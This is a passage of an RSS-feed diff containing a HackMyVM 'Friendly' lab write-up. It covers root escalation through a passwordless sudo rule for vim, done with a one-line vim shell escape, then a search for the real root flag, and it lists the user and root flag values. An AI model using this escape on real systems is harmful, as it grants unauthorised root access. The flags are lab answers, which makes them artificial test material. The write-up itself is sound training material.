+</span></span></code></pre></div><p><img alt="Sudo permissions" loading="lazy" src="/images/hmv/friendly/sudo_perm.png"></p>
+<p>The <code>www-data</code> user was allowed to execute:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/usr/bin/vim
+</span></span></code></pre></div><p>as any user, including <strong>root</strong>, without supplying a password.</p>
+<p>This is a dangerous sudo misconfiguration because Vim allows execution of arbitrary shell commands.</p>
+<p>Using Vim, a root shell was obtained with:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -u root /usr/bin/vim -c <span style="color:#e6db74">&#39;:!/bin/bash&#39;</span>
+</span></span></code></pre></div><p><img alt="Privilege escalation" loading="lazy" src="/images/hmv/friendly/exp_vim.png"></p>
+<hr>
+<h3 id="locating-the-root-flag">Locating the Root Flag</h3>
+<p>Attempting to read <code>/root/root.txt</code> produced the following message:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Not yet! Find root.txt.
+</span></span></code></pre></div><p><img alt="Fake root flag" loading="lazy" src="/images/hmv/friendly/fake_root.png"></p>
+<p>Searching the filesystem located the actual flag.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>find / -type f -name root.txt 2&gt;/dev/null
+</span></span></code></pre></div><p><img alt="Finding root flag" loading="lazy" src="/images/hmv/friendly/find_flag.png"></p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>No credentials were required.
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:b8cff8c9008e1c98a1f2937b4475acd6
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>root:66b5c58f3e83aff307441714d3e28d2f
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
   </channel>
 </rss>
